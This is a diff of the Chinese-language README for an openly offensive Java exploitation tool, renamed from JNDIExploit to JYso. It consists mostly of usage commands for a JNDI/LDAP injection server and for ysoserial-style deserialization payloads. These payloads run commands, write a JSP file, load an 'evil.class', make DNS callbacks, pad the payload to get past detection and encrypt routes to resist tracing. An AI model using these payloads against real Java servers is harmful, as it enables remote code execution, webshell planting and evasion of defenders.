@@ -2,10 +2,10 @@
 
 ```所有使用示例，用的是Yakit的FUZZ语法```
 
-使用 ```java -jar JNDIExploit-[version].jar --jndi -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
+使用 ```java -jar JYso-[version].jar --jndi -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
 ```
-Usage: java -jar JNDIExploit-[version].jar --jndi [options]
+Usage: java -jar JYso-[version].jar --jndi [options]
   Options:
   * -i,  --ip       Local ip address  (default: 0.0.0.0)
     -rP, --rmiPort  rmi bind port (default: 1099)
@@ -22,12 +22,12 @@ Usage: java -jar JNDIExploit-[version].jar --jndi [options]
 
 + 一般启动示例
 ```
-java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
+java -jar JYso-[version].jar --jndi -i 127.0.0.1
 ```
 
 + 需要账号密码认证的情况下
 ```shell
-java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1 -u "dc=ex" -p "123456"
+java -jar JYso-[version].jar --jndi -i 127.0.0.1 -u "dc=ex" -p "123456"
 ```
 
 + 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
@@ -44,7 +44,7 @@ http://111.229.10.212:3456/setPathAlias?a=Deserialization/CommonsCollections6/co
 
 + 对路由加密反溯源，启动时需要把 AESkey 加上
 ```
-java -jar JNDIExploit-2.6.jar --jndi -i 127.0.0.1 -ak 3yWm2mOpXudIPTqM
+java -jar JYso-2.6.jar --jndi -i 127.0.0.1 -ak 3yWm2mOpXudIPTqM
 ```
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230704215102.png)
@@ -648,7 +648,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 ```text
 [root]#~  Shout Out to Yzmm / Shxjia / Y4er / N1nty / C0ny1 / Phith0n / Kezibei
 [root]#~  AND OF COURSE TO THE All MIGHTY @frohoff
-[root]#~  Usage: java -jar JNDIExploit-[version].jar -yso 1 -g [payload] -p '[command]' [options]
+[root]#~  Usage: java -jar JYso-[version].jar -yso 1 -g [payload] -p '[command]' [options]
 [root]#~  Available payload types:
 log4j:WARN No appenders could be found for logger (org.reflections.Reflections).
 log4j:WARN Please initialize the log4j system properly.
@@ -725,7 +725,7 @@ log4j:WARN See http://logging.apache.org/log4j/1.2/faq.html#noconfig for more in
      Wicket1                                     @jacob-baines                          wicket-util:6.23.0, slf4j-api:1.6.4
 
 
-usage: JNDIExploit-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg>] [-et] [-f <arg>] [-g <arg>] [-gen] [-gzk <arg>]
+usage: JYso-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg>] [-et] [-f <arg>] [-g <arg>] [-gen] [-gzk <arg>]
        [-h] [-hk <arg>] [-ht <arg>] [-hv <arg>] [-i] [-j] [-mcl] [-n <arg>] [-ncs] [-o] [-p <arg>] [-pw <arg>] [-u <arg>]
        
  -g,--gadget <arg>                           Java deserialization gadget
@@ -753,7 +753,7 @@ usage: JNDIExploit-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg
 
 Recommended Usage: -g [payload] -p '[command]' -dt 1 -dl 50000 -o -i
 If you want your payload being extremely short，you could just use:
-java -jar JNDIExploit-[version].jar -yso 1 -g [payload] -p '[command]'
+java -jar JYso-[version].jar -yso 1 -g [payload] -p '[command]'
 ```
 
 ## 利用方式
@@ -869,37 +869,37 @@ base64 编码</font>。
 **命令执行示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
 ```
 
 **DNSLOG示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'DL-xxx.org'
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'DL-xxx.org'
 ```
 
 **脚本引擎解析 JS 代码示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **文件写入示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'WF-/tmp/1.jsp#PCVAcGFnZSBwYWdlR.....'
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'WF-/tmp/1.jsp#PCVAcGFnZSBwYWdlR.....'
 ```
 
 **触发 JNDI 查询注入示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **普通命令执行示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'open -a Calculator.app'
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'open -a Calculator.app'
 ```
 
 ### 任意自定义代码
@@ -911,7 +911,7 @@ java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections1 -p 'open -a Ca
 示例：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections3 -p LF-/tmp/evil.class
+java -jar JYso-[version].jar -yso 1 -g CommonsCollections3 -p LF-/tmp/evil.class
 ```
 
 ### 普通命令执行
@@ -921,7 +921,7 @@ java -jar JNDIExploit-[version].jar -yso 1 -g CommonsCollections3 -p LF-/tmp/evi
 **普通命令执行示例**：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsBeanutils2 -p 'open -a Calculator.app'
+java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils2 -p 'open -a Calculator.app'
 ```
 
 ### URLDNS 探测目标类
@@ -957,7 +957,7 @@ java -jar JNDIExploit-[version].jar -yso 1 -g CommonsBeanutils2 -p 'open -a Calc
 示例：`all:xxxxxx.dns.log`
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
+java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 ```
 
 ### 其他利用链的拓展
@@ -1036,7 +1036,7 @@ java -jar JNDIExploit-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 例如：
 
 ```shell
-java -jar JNDIExploit-[version].jar -yso 1 -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
+java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
 ```
 
 可以生成填充了 50000 个脏字符的序列化数据
